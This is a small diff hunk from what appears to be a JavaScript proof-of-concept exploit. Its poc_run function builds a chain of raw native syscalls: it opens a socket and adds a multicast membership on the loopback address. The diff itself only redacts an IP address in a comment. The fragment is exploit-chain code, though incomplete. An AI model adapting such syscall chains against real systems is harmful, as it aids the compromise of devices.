@@ -3,7 +3,7 @@ function poc_run() {
   const t = native_context.targets;
   const mr = malloc(8);
   write32(mr, 0x010101ef);  // 239.1.1.1
-  write32(mr + 4, 0x0100007f); // 127.0.0.1
+  write32(mr + 4, 0x0100007f); // <redacted-ip>
   return [
     { rax: 0x61, address: t.syscall_wrapper, args: [2, 2, 0], tag: 'sock4' },
     { rax: 0x69, address: t.syscall_wrapper, args: [5, 0, 12, mr, 8], tag: 'add_normal' },
